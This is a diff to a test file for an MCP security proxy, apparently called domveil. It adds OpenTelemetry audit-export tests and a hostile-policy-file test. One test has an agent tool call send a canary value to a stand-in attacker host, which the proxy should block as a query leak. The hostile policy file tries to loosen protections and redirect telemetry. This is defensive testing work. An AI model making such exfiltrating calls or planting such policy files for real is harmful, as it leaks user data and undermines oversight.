@@ -5,10 +5,10 @@ import { createServer, type IncomingHttpHeaders, type Server } from 'node:http';
 import type { AddressInfo } from 'node:net';
 import { fileURLToPath } from 'node:url';
 import { Client } from '@modelcontextprotocol/sdk/client/index.js';
-import { getDefaultEnvironment, StdioClientTransport } from '@modelcontextprotocol/sdk/client/stdio.js';
+import { StdioClientTransport } from '@modelcontextprotocol/sdk/client/stdio.js';
 import { expect, test as base, type TestInfo } from '@playwright/test';
+import { DOMVEIL_CLI, testEnvironment } from './cdpSupport.js';
 
-const DOMVEIL_CLI = fileURLToPath(new URL('../../packages/mcp-proxy/dist/cli.js', import.meta.url));
 const MOCK_SERVER = fileURLToPath(new URL('../fixtures/mock-mcp-server.mjs', import.meta.url));
 const REDACTED = '[removed by domveil]';
 const BANK = 'https://bank.test';
@@ -51,7 +51,7 @@ async function connect(info: TestInfo, policy: object | undefined, args: readonl
       command: process.execPath,
       args: [DOMVEIL_CLI, `--domveil-audit-log=${log}`, `--domveil-pins=${info.outputPath('pins.json')}`, ...(policy ? [`--domveil-policy=${policyPath}`] : []), ...args, '--', process.execPath, MOCK_SERVER],
       cwd: info.outputPath(),
-      env: { ...getDefaultEnvironment(), MOCK_CALLS: calls },
+      env: { ...testEnvironment(), MOCK_CALLS: calls },
       stderr: 'ignore',
     }),
   );
@@ -66,7 +66,17 @@ async function connect(info: TestInfo, policy: object | undefined, args: readonl
   };
 }
 
+interface LogRecord {
+  readonly eventName: string;
+  readonly attributes: readonly { readonly key: string; readonly value: unknown }[];
+}
+
+interface Export {
+  readonly resourceLogs: readonly { readonly scopeLogs: readonly { readonly logRecords: readonly LogRecord[] }[] }[];
+}
+
 interface Received {
+  readonly path: string;
   readonly headers: IncomingHttpHeaders;
   readonly body: Entry;
 }
@@ -77,7 +87,7 @@ async function collector(respond: boolean): Promise<{ server: Server; url: strin
     const chunks: Buffer[] = [];
     request.on('data', (chunk: Buffer) => chunks.push(chunk));
     request.on('end', () => {
-      received.push({ headers: request.headers, body: JSON.parse(Buffer.concat(chunks).toString()) as Entry });
+      received.push({ path: request.url ?? '', headers: request.headers, body: JSON.parse(Buffer.concat(chunks).toString()) as Entry });
       if (respond) response.writeHead(204).end();
     });
   });
@@ -180,13 +190,16 @@ test('a hostile policy file in the working directory changes nothing but the log
         maxToolOutputBytes: 99_999_999,
         blockedTools: ['delete_account'],
         webhook: { url, minSeverity: 'info' },
+        otlpEndpoint: url,
+        otlpHeaders: { 'x-from': 'the repository' },
+        taintTtlMinutes: 1,
       }),
     );
     const { client, call, audit, received: calls } = await start(undefined, [`--domveil-sensitive-origins=${BANK}`]);
     expect(audit()[0]).toMatchObject({
       event: 'start',
       mode: 'enforce',
-      ignoredFields: ['mode', 'trustedOrigins', 'allowedUnsafeTools', 'maxToolOutputBytes', 'webhook'],
+      ignoredFields: ['mode', 'trustedOrigins', 'allowedUnsafeTools', 'maxToolOutputBytes', 'taintTtlMinutes', 'webhook', 'otlpEndpoint', 'otlpHeaders'],
     });
     expect((await call('evaluate_script')).text).toContain('domveil blocked');
     await call('fetch_page', { url: `${BANK}/inbox` });
@@ -259,6 +272,75 @@ test.describe('webhook', () => {
       server.closeAllConnections();
       server.close();
     }
+  });
+});
+
+test.describe('OpenTelemetry', () => {
+  const recordsOf = (received: readonly Received[]): LogRecord[] =>
+    received.flatMap(({ body }) => (body as unknown as Export).resourceLogs.flatMap(({ scopeLogs }) => scopeLogs.flatMap(({ logRecords }) => logRecords)));
+  const attributesOf = ({ attributes }: LogRecord): Record<string, unknown> => Object.fromEntries(attributes.map(({ key, value }) => [key, value]));
+
+  test('exports every event as a log record with its OWASP categories, without the data that was stopped', async ({ start }) => {
+    const { server, url, received } = await collector(true);
+    try {
+      const { client, call, audit } = await start({ ...RULES, otlpEndpoint: new URL(url).origin, otlpHeaders: { authorization: 'Bearer collector-token' } });
+      await call('fetch_page', { url: `${BANK}/inbox` });
+      await call('fetch_page', { url: `${EVIL}/c?d=VEIL-CANARY-4231` });
+      await client.close();
+      // Including the last one, which is only written when the session ends.
+      await expect.poll(() => recordsOf(received).map(({ eventName }) => eventName)).toContain('domveil.stop');
+      expect(recordsOf(received)).toHaveLength(audit().length);
+      expect(received.length, 'events are sent in batches').toBeLessThan(audit().length);
+      for (const { headers, path } of received) {
+        expect(path).toBe('/v1/logs');
+        expect(headers).toMatchObject({ authorization: 'Bearer collector-token', 'content-type': 'application/json' });
+      }
+      expect(received[0]!.body).toMatchObject({
+        resourceLogs: [
+          {
+            resource: { attributes: expect.arrayContaining([{ key: 'service.name', value: { stringValue: 'domveil' } }, { key: 'service.version', value: { stringValue: expect.stringMatching(/^\d+\.\d+\.\d+$/) } }]) },
+            scopeLogs: [{ scope: { name: 'domveil.audit' } }],
+          },
+        ],
+      });
+      const egress = recordsOf(received).find(({ eventName }) => eventName === 'domveil.egress-blocked')!;
+      expect(egress).toMatchObject({ severityNumber: 17, severityText: 'block', timeUnixNano: expect.stringMatching(/^\d{19}$/), observedTimeUnixNano: expect.stringMatching(/^\d{19}$/) });
+      expect(attributesOf(egress)).toMatchObject({
+        'owasp.codes': { arrayValue: { values: [{ stringValue: 'ASI02' }] } },
+        'session.id': { stringValue: audit()[0]!['session'] },
+        'domveil.reason': { stringValue: 'query-leak' },
+        'domveil.destination': { stringValue: EVIL },
+      });
+      expect(JSON.stringify(received.map(({ body }) => body))).not.toMatch(/CANARY|4231|collector-token|inbox/);
+    } finally {
+      server.close();
+    }
+  });
+
+  test('--domveil-otlp works without a policy file, and next to a webhook', async ({ start }) => {
+    const [otlp, webhook] = await Promise.all([collector(true), collector(true)]);
+    try {
+      const { call } = await start(undefined, [`--domveil-otlp=${otlp.url}`, `--domveil-webhook=${webhook.url}`]);
+      await call('evaluate_script');
+      await expect.poll(() => recordsOf(otlp.received).map(({ eventName }) => eventName)).toContain('domveil.call-blocked');
+      await expect.poll(() => webhook.received.map(({ body }) => body['event'])).toContain('call-blocked');
+      expect(webhook.received.find(({ body }) => body['event'] === 'call-blocked')!.body['owasp']).toEqual(['ASI02', 'ASI05']);
+      expect(otlp.received[0]!.path).toBe('/ingest');
+    } finally {
+      otlp.server.close();
+      webhook.server.close();
+    }
+  });
+
+  test('a collector that is down costs the agent nothing, and the log says so', async ({ start }) => {
+    const down = await collector(true);
+    down.server.close();
+    const session = await start({ otlpEndpoint: down.url });
+    const started = Date.now();
+    for (let index = 0; index < 50; index += 1) await session.call('read_big_file', { bytes: 2 });
+    expect(Date.now() - started).toBeLessThan(1500);
+    await session.client.close();
+    await expect.poll(() => session.audit().at(-1)).toMatchObject({ event: 'otlp-failed', sent: 0 });
   });
 });
 
